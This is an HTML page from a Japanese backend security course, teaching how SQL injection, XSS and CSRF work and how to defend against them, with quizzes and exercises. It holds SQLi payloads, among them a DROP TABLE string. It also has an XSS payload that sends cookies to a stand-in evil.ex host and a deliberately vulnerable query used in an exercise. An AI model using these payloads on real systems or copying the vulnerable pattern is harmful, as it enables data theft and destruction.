@@ -1,0 +1,328 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>第3段階・第5章：Web セキュリティ実践（SQLi / XSS / CSRF）｜バックエンド開発 学習テキスト</title>
+  <link rel="stylesheet" href="../assets/style.css">
+</head>
+<body data-stage="stage3" data-chapter-id="s3-ch05">
+  <header class="topbar">
+    <div class="topbar-left">
+      <button id="menu-btn" class="menu-btn" type="button">☰ 目次</button>
+      <a class="brand" href="../index.html">
+        <span class="brand-badge">STAGE 3</span>
+        <span>バックエンド開発 学習テキスト</span>
+      </a>
+    </div>
+    <div class="topbar-right">
+      <button id="theme-toggle" class="theme-toggle" type="button">🌙 ダークモード</button>
+    </div>
+  </header>
+
+  <div class="layout">
+    <aside id="sidebar" class="sidebar">
+      <div class="sidebar-section">
+        <div class="sidebar-title">ポータル・段階切替</div>
+        <ul class="nav-list" style="margin-bottom:8px;">
+          <li class="nav-item"><a class="nav-link" href="../index.html">← トップ・進捗に戻る</a></li>
+        </ul>
+        <div id="stage-switch" class="stage-switch"></div>
+      </div>
+      <div class="sidebar-section">
+        <div class="sidebar-title">第3段階：DB連携・認証・セキュリティ</div>
+        <ul id="stage-nav" class="nav-list"></ul>
+      </div>
+      <div class="sidebar-section">
+        <div class="sidebar-title">この章の見出し</div>
+        <ul id="page-toc" class="toc-list"></ul>
+      </div>
+    </aside>
+
+    <main class="main">
+      <div class="container">
+        <header class="chapter-header">
+          <div class="chapter-meta">
+            <span class="pill pill-primary">第3段階</span>
+            <span class="pill">第5章 / 全7章</span>
+            <span class="pill">目安：40分</span>
+          </div>
+          <h1>第5章：Web セキュリティ実践（SQLi / XSS / CSRF / バリデーション）</h1>
+          <p class="lead">
+            インターネットに公開するアプリに必須の「攻撃の仕組みと守り方」を体系的に学びます。実際に攻撃文字列を入力できる <strong>SQL インジェクション・シミュレーター</strong>で、なぜプレースホルダが最強なのかを体感しましょう。
+          </p>
+        </header>
+
+        <div class="goals-box">
+          <h3>この章の到達目標</h3>
+          <ul>
+            <li>SQL インジェクションが成立するメカニズムと、プレースホルダによる完全防御を説明できる</li>
+            <li>XSS の仕組みと React＋<code>HttpOnly</code> Cookie による二段構えの防御を理解している</li>
+            <li>CSRF の攻撃フローと <code>SameSite</code> / CORS / JSON API による防御を理解している</li>
+            <li>サーバー側バリデーション・セキュリティヘッダー（<code>helmet</code>）・レート制限の役割を説明できる</li>
+          </ul>
+        </div>
+
+        <h2 id="sqli-sim">1. インタラクティブ SQL インジェクション体験シミュレーター</h2>
+        <p>
+          下の入力欄に検索キーワード（またはプリセット攻撃ボタン）を入れて、<strong>危険な文字列連結 SQL</strong> と <strong>安全なプレースホルダ SQL</strong> の違いをリアルタイムで見比べてみましょう。
+        </p>
+
+        <div class="sim-box">
+          <div class="sim-tabs">
+            <button class="sim-tab active" type="button" data-sqli-preset="sato@example.com">通常入力：sato@example.com</button>
+            <button class="sim-tab" type="button" data-sqli-preset="' OR '1'='1">🚨 攻撃①：' OR '1'='1</button>
+            <button class="sim-tab" type="button" data-sqli-preset="'; DROP TABLE loans; --">🚨 攻撃②：'; DROP TABLE loans; --</button>
+          </div>
+          <div style="margin-bottom:14px;">
+            <label for="sqli-input" style="display:block; font-size:0.86rem; font-weight:700; margin-bottom:4px;">ユーザーがフォームに入力した email の値：</label>
+            <input id="sqli-input" type="text" value="sato@example.com" style="width:100%; padding:9px 12px; border-radius:6px; border:1.5px solid var(--border-strong); background:var(--surface-alt); color:var(--text); font-family:monospace; font-size:0.92rem;">
+          </div>
+          <div class="grid-2" style="margin-top:0;">
+            <div>
+              <h4 style="margin:0 0 6px; color:var(--danger);">❌ 危険：文字列連結（SQLi 発生！）</h4>
+              <div class="code-block" style="margin:0 0 8px;">
+                <div class="code-header"><span>DB に届く SQL 文</span></div>
+                <pre><code id="sqli-bad-sql"></code></pre>
+              </div>
+              <p id="sqli-bad-result" style="font-size:0.86rem; margin:0;"></p>
+            </div>
+            <div>
+              <h4 style="margin:0 0 6px; color:var(--accent);">✅ 安全：プレースホルダ（完全防御）</h4>
+              <div class="code-block" style="margin:0 0 8px;">
+                <div class="code-header"><span>SQL 構造とパラメータを分離送信</span></div>
+                <pre><code id="sqli-good-sql"></code></pre>
+              </div>
+              <p id="sqli-good-result" style="font-size:0.86rem; margin:0;"></p>
+            </div>
+          </div>
+        </div>
+
+        <h2 id="xss-defense">2. XSS（クロスサイトスクリプティング）と二段構えの防御</h2>
+        <p>
+          たとえば書籍タイトルに <code>&lt;img src=x onerror="fetch('https://evil.ex?c='+document.cookie)"&gt;</code> のような HTML/JS を登録させ、他のユーザーが一覧画面を開いた瞬間にブラウザ上で悪意ある JS を実行させる攻撃です。
+        </p>
+
+        <div class="grid-2">
+          <div class="card">
+            <h4>防御①：表示時の自動エスケープ</h4>
+            <p style="font-size:0.88rem; margin-bottom:0;">
+              React の JSX（<code>&lt;td&gt;{book.title}&lt;/td&gt;</code>）は <code>&lt;</code> や <code>&gt;</code> を自動で安全な文字（<code>&amp;lt;</code>）に変換するため、スクリプトは実行されず単なる文字として表示されます。<strong><code>dangerouslySetInnerHTML</code> は使わない</strong>こと！
+            </p>
+          </div>
+          <div class="card">
+            <h4>防御②：<code>HttpOnly</code> Cookie</h4>
+            <p style="font-size:0.88rem; margin-bottom:0;">
+              万が一 XSS が起きても、JWT を <code>localStorage</code> ではなく <strong><code>HttpOnly</code> Cookie</strong> に保管していれば、攻撃 JS から <code>document.cookie</code> でトークンを盗めません。
+            </p>
+          </div>
+        </div>
+
+        <h2 id="csrf-defense">3. CSRF（クロスサイトリクエストフォージェリ）の仕組みと対策</h2>
+        <p>
+          ブラウザは「対象ドメイン宛てのリクエストに Cookie を自動で付けて送る」性質があります。これを悪用し、罠ページを踏んだユーザーのブラウザから勝手に削除・送金リクエストを送らせるのが <strong>CSRF</strong> です。
+        </p>
+
+        <div class="diagram-box">
+          <svg viewBox="0 0 760 150" width="100%" style="max-width:740px; height:auto;" aria-label="CSRF攻撃と防御図">
+            <rect x="15" y="25" width="180" height="65" rx="8" fill="#fef2f2" stroke="#dc2626" stroke-width="2"/>
+            <text x="105" y="50" text-anchor="middle" fill="#b91c1c" font-size="12" font-weight="700">罠サイト evil.example</text>
+            <text x="105" y="72" text-anchor="middle" fill="#475569" font-size="10.5">隠しフォーム/JSで送信</text>
+
+            <rect x="275" y="25" width="200" height="65" rx="8" fill="#eff6ff" stroke="#2563eb" stroke-width="2"/>
+            <text x="375" y="50" text-anchor="middle" fill="#1e40af" font-size="12" font-weight="700">被害者のブラウザ</text>
+            <text x="375" y="72" text-anchor="middle" fill="#475569" font-size="10.5">正規Cookieを保持中</text>
+
+            <rect x="555" y="25" width="190" height="65" rx="8" fill="#f0fdfa" stroke="#0d9488" stroke-width="2"/>
+            <text x="650" y="50" text-anchor="middle" fill="#0f766e" font-size="12" font-weight="700">あなたの API</text>
+            <text x="650" y="72" text-anchor="middle" fill="#475569" font-size="10.5">CORS + SameSite で遮断!</text>
+
+            <line x1="195" y1="57" x2="270" y2="57" stroke="#dc2626" stroke-width="2"/>
+            <polygon points="275,57 265,51 265,63" fill="#dc2626"/>
+            <line x1="475" y1="57" x2="550" y2="57" stroke="#0d9488" stroke-width="2" stroke-dasharray="5,3"/>
+            <text x="380" y="128" text-anchor="middle" fill="#0f766e" font-size="12" font-weight="700">対策：JSON API（Content-Type: application/json）＋ 厳格な CORS origin ＋ SameSite Cookie の3点セット！</text>
+          </svg>
+        </div>
+
+        <h2 id="validation-and-extras">4. サーバー側バリデーション ＋ 仕上げの2パッケージ（helmet / rate-limit）</h2>
+        <p>
+          HTML の <code>required</code> や React のチェックは「画面の使いやすさ」のためであり、API を直接叩かれれば素通りします。必ずサーバー側でも<strong>型・空文字・文字数上限・日付妥当性</strong>を検証しましょう。
+        </p>
+
+        <div class="code-block">
+          <div class="code-header"><span>JavaScript（バリデーション関数 ＋ helmet ＋ ログイン総当たり対策）</span><button class="copy-btn" type="button">コピー</button></div>
+<pre><code class="lang-js">import helmet from "helmet";
+import rateLimit from "express-rate-limit";
+
+// 1. セキュリティ用 HTTP ヘッダーを一括付与（クリックジャッキング・XSS 緩和など）
+app.use(helmet());
+
+// 2. ログイン API への総当たり攻撃対策（15分で最大20回まで）
+const loginLimiter = rateLimit({
+  windowMs: 15 * 60 * 1000,
+  max: 20,
+  message: { error: "試行回数が多すぎます。しばらくしてから再試行してください" },
+});
+app.use("/api/auth/login", loginLimiter);
+
+// 3. 実在する日付（"2026-02-30" を弾く！）を検証するユーティリティ
+export function isValidIsoDate(value) {
+  if (typeof value !== "string" || !/^\d{4}-\d{2}-\d{2}$/.test(value)) return false;
+  const d = new Date(`${value}T00:00:00Z`);
+  return !Number.isNaN(d.getTime()) &amp;&amp; d.toISOString().slice(0, 10) === value;
+}</code></pre>
+        </div>
+
+        <h2 id="quiz">5. 理解度チェッククイズ</h2>
+
+        <div class="quiz-box" data-explain="LIKE 検索でも文字列連結すると SQLi が成立します。'%' はパラメータ配列側（[`%${keyword}%`]）に付けてプレースホルダ $1 で渡すのが正解です。">
+          <div class="quiz-q">Q1. 部分一致検索（<code>ILIKE</code>）を SQL インジェクションなしで安全に書く方法は？</div>
+          <div class="quiz-options">
+            <button class="quiz-opt" type="button" data-correct="false">A. <code>pool.query(`SELECT * FROM books WHERE title ILIKE '%${q}%'`)</code></button>
+            <button class="quiz-opt" type="button" data-correct="true">B. <code>pool.query("SELECT id, title FROM books WHERE title ILIKE $1", [`%${q}%`])</code></button>
+            <button class="quiz-opt" type="button" data-correct="false">C. <code>pool.query("SELECT * FROM books WHERE title ILIKE '%$1%'", [q])</code></button>
+          </div>
+          <div class="quiz-feedback"></div>
+        </div>
+
+        <div class="quiz-box" data-explain="HTML の required や React のバリデーションはブラウザ画面をバイパスして curl 等で API を直接叩かれると簡単にすり抜けられます。必ずサーバー側でも検証します。">
+          <div class="quiz-q">Q2. React 側で「空文字チェック」「文字数上限チェック」を書いた場合、Express 側でもチェックは必要？</div>
+          <div class="quiz-options">
+            <button class="quiz-opt" type="button" data-correct="false">A. 不要。フロントで弾いているから絶対に空文字は届かない</button>
+            <button class="quiz-opt" type="button" data-correct="true">B. 必須。<code>curl</code> や DevTools から直接 API を叩けるため、サーバー側が最後の砦になる</button>
+          </div>
+          <div class="quiz-feedback"></div>
+        </div>
+
+        <div class="quiz-box" data-explain="レート制限（express-rate-limit）は、短時間に何千回もパスワードを試すブルートフォース（総当たり）攻撃や DoS 攻撃を緩和します。">
+          <div class="quiz-q">Q3. <code>/api/auth/login</code> にレート制限（回数制限）を導入する主な目的は？</div>
+          <div class="quiz-options">
+            <button class="quiz-opt" type="button" data-correct="false">A. SQL インジェクションを防ぐため</button>
+            <button class="quiz-opt" type="button" data-correct="true">B. パスワードの総当たり（ブルートフォース）攻撃を防ぐため</button>
+            <button class="quiz-opt" type="button" data-correct="false">C. CORS エラーを消すため</button>
+          </div>
+          <div class="quiz-feedback"></div>
+        </div>
+
+        <h2 id="hands-on">6. ハンズオン演習（2問）</h2>
+
+        <div class="exercise-box">
+          <div class="exercise-header">
+            <span class="exercise-title">演習1：<code>isValidIsoDate</code> を使って「ありえない日付」を弾くテストを動かそう</span>
+            <span class="pill pill-accent">WSL 実験</span>
+          </div>
+          <p>
+            正規表現 <code>/^\d{4}-\d{2}-\d{2}$/</code> だけだと <code>"2026-02-30"</code>（2月30日）や <code>"2026-13-99"</code> を通してしまい、PostgreSQL の <code>DATE</code> 型へ <code>INSERT</code> した瞬間に <code>500</code> エラーで落ちます。第4節の <code>isValidIsoDate</code> を WSL の <code>node -e</code> で試してみましょう。
+          </p>
+          <div class="reveal-controls"><button class="btn btn-primary" type="button" data-reveal-target="s3c5-ex1" data-label-show="テストコマンドを見る" data-label-hide="閉じる">テストコマンドを見る</button></div>
+          <div id="s3c5-ex1" class="reveal-panel">
+            <div class="code-block" style="margin:0;"><div class="code-header"><span>bash（WSL で即テスト）</span><button class="copy-btn" type="button">コピー</button></div>
+<pre><code>node -e '
+const ok = (v) => typeof v === "string" &amp;&amp; /^\d{4}-\d{2}-\d{2}$/.test(v) &amp;&amp; !Number.isNaN(new Date(v+"T00:00:00Z").getTime()) &amp;&amp; new Date(v+"T00:00:00Z").toISOString().slice(0,10) === v;
+console.log("2026-12-15:", ok("2026-12-15")); // true
+console.log("2026-02-30:", ok("2026-02-30")); // false!
+console.log("2026-13-01:", ok("2026-13-01")); // false!
+'</code></pre></div>
+          </div>
+        </div>
+
+        <div class="exercise-box">
+          <div class="exercise-header">
+            <span class="exercise-title">演習2：SQLi ＋ バリデーション不備のある書籍検索・登録 API を安全化しよう</span>
+            <span class="pill pill-accent">修正演習</span>
+          </div>
+          <p>次の危険な検索 API を、SQLi 安全＆空文字・長すぎる検索語の制限（最大100文字）つきに書き直してください。</p>
+          <div class="code-block" style="margin:10px 0;"><div class="code-header"><span>危険なコード</span></div>
+<pre><code class="lang-js">app.get("/api/books/search", async (req, res) => {
+  const { q, category } = req.query;
+  const result = await pool.query(
+    `SELECT * FROM books WHERE category = '${category}' AND title ILIKE '%${q}%'`
+  );
+  res.json(result.rows);
+});</code></pre></div>
+          <div class="reveal-controls"><button class="btn btn-primary" type="button" data-reveal-target="s3c5-ex2" data-label-show="安全な修正版を見る" data-label-hide="閉じる">安全な修正版を見る</button></div>
+          <div id="s3c5-ex2" class="reveal-panel">
+            <div class="code-block" style="margin:0;"><div class="code-header"><span>安全な修正版</span><button class="copy-btn" type="button">コピー</button></div>
+<pre><code class="lang-js">app.get("/api/books/search", async (req, res, next) => {
+  const q = typeof req.query.q === "string" ? req.query.q.trim() : "";
+  const category = typeof req.query.category === "string" ? req.query.category.trim() : "";
+
+  if (q.length &gt; 100 || category.length &gt; 50) {
+    return res.status(400).json({ error: "検索条件が長すぎます" });
+  }
+  try {
+    const result = await pool.query(
+      `SELECT id, title, author, category, published_year
+       FROM books
+       WHERE ($1 = '' OR category = $1)
+         AND title ILIKE $2
+       ORDER BY id ASC`,
+      [category, `%${q}%`]
+    );
+    res.json(result.rows);
+  } catch (err) {
+    next(err);
+  }
+});</code></pre></div>
+          </div>
+        </div>
+
+        <section class="chapter-complete-bar">
+          <div>
+            <strong>第3段階・第5章 完了チェック</strong>
+            <p id="complete-status-text" style="margin:4px 0 0; font-size:0.88rem; color:var(--text-muted);"></p>
+          </div>
+          <button id="mark-complete-btn" class="btn btn-primary" type="button">この章を完了にする</button>
+        </section>
+
+        <nav class="chapter-nav">
+          <a href="./ch04-authorization-idor.html">
+            <span class="nav-dir">← 前の章</span>
+            <span class="nav-title">第4章：認可（アクセス制御）と IDOR 防御</span>
+          </a>
+          <a class="nav-next" href="./ch06-react-auth-integration.html">
+            <span class="nav-dir">次の章へ →</span>
+            <span class="nav-title">第6章：React 側の認証連携と状態管理</span>
+          </a>
+        </nav>
+      </div>
+    </main>
+  </div>
+
+  <script src="../assets/app.js"></script>
+  <script>
+    (function () {
+      const input = document.getElementById("sqli-input");
+      const badSql = document.getElementById("sqli-bad-sql");
+      const badRes = document.getElementById("sqli-bad-result");
+      const goodSql = document.getElementById("sqli-good-sql");
+      const goodRes = document.getElementById("sqli-good-result");
+      const tabs = document.querySelectorAll("[data-sqli-preset]");
+
+      function update(val) {
+        badSql.textContent = `SELECT id, name, email FROM members\nWHERE email = '${val}';`;
+        goodSql.textContent = `SQL構造: SELECT id, name, email FROM members\n         WHERE email = $1;\n値($1):  ${JSON.stringify(val)}`;
+
+        if (val.includes("'")) {
+          badRes.innerHTML = `<strong style="color:var(--danger);">🚨 危険！</strong> シングルクォート <code>'</code> によって文字列が閉じられ、入力の続きが <strong>SQL 命令として実行</strong>されてしまいます！`;
+          goodRes.innerHTML = `<strong style="color:var(--accent);">🛡️ 完全防御！</strong> 入力全体がただの1つの文字列値として比較されるため、<code>email</code> が文字通り <code>${val.replace(/</g, "&lt;")}</code> の人を探して 0件で終了します。`;
+        } else {
+          badRes.textContent = "通常の文字列なら動きますが、攻撃文字 ' を1つ入れられた瞬間に破綻します。";
+          goodRes.textContent = "通常入力も攻撃入力も同じ安全な仕組みで処理されます。";
+        }
+      }
+
+      input.addEventListener("input", () => update(input.value));
+      tabs.forEach((t) => {
+        t.addEventListener("click", () => {
+          tabs.forEach((x) => x.classList.remove("active"));
+          t.classList.add("active");
+          input.value = t.dataset.sqliPreset;
+          update(input.value);
+        });
+      });
+      update(input.value);
+    })();
+  </script>
+</body>
+</html>
